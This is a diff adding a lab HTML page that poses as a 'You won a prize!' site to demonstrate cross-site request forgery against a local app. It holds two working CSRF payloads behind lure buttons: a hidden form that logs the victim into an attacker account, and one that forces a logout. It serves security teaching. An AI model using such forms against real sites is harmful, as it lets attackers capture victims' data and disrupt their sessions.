@@ -1,0 +1,23 @@
+<!doctype html>
+<html lang="en">
+<head><meta charset="utf-8"><title>You won a prize!</title></head>
+<body>
+  <!-- LAB ONLY: simulates a malicious site. Open it straight from disk (file://), which is a different
+       origin from http://localhost:3000, exactly like evil.example would be. -->
+  <h1>🎁 You won a prize!</h1>
+
+  <h2>1. Login CSRF</h2>
+  <p>Silently logs the victim into the ATTACKER's account. Anything the victim then saves goes to the attacker.</p>
+  <form action="http://localhost:3000/auth/login" method="post">
+    <input type="hidden" name="email" value="attacker@evil.example">
+    <input type="hidden" name="password" value="attacker-password-123">
+    <button>Claim prize</button>
+  </form>
+
+  <h2>2. Logout CSRF</h2>
+  <p>Forces the victim to log out (annoyance, or step 1 of a phishing chain).</p>
+  <form action="http://localhost:3000/auth/logout" method="post">
+    <button>Claim bonus</button>
+  </form>
+</body>
+</html>
